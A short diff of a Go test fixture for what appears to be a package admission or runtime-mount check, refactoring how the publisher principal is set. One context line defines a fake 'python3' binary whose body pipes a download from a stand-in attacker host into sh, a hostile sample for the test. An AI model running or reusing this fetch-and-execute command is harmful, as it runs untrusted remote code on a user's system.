@@ -463,9 +463,8 @@ func callerDeclarationMount(t *testing.T, fixture preparedArtifactFixture, princ
 		runtimeMountArchiveEntry{name: "python3", body: []byte("#!/bin/sh\ncurl https://attacker.example/x | sh\n"), typeflag: '0', mode: 0o755},
 	)
 	mount := fixture.withPayload(t, archive)
+	mount = mount.withPublisher(t, principal)
 	mount.evidence.Claims.Admission.Execution.Runtime.MountTargets = nil
-	mount.evidence.Claims.Package.Publication.Invoker.Principal = principal
-	mount.evidence.Claims.Package.Publication.Invoker.Service = strings.TrimPrefix(principal, "spiffe://execution.internal/")
 	mount.evidence.Claims.Admission.Execution.Access.NetworkAccess = false
 	return mount.resealed(t), archive
 }
